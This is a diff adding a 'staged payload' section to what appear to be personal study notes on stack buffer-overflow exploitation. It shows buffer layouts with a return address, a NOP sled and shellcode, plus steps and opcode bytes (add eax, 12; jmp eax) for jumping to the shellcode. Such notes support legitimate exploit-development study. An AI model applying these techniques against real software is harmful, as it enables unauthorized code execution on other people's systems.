@@ -498,4 +498,12 @@ buffer='A' * 2606 + 'B' * 4 + badchars`
 `buffer='A' * 2606 + '\x8f\x35\x4a\x5f' + "\x90" * 16 + shellcode + 'C' * (3500-2606-4-351-16)`    
 18.
 
-
+**STAGED PAYLOAD**
+If extending the buffer doesnt work , we need a staged payload
+1. identify which register brings you to your buffer. just right click and follow in dump and see if your buffer is there
+2. notice if there is anything infront of your buffer AAA.....
+3. If there is we need to add opcode for example
+`add eax, 12`    
+`jmp eax`    
+So essentially what we are doing is adding to the payload to override the things in front launch jmp eax where your shellcode is stored.    
+change buffer to `crash = "\x41" * 4368 + "B" * 4 + "\x83\xc0\x0c\xff\xe0\x90\x90"`     
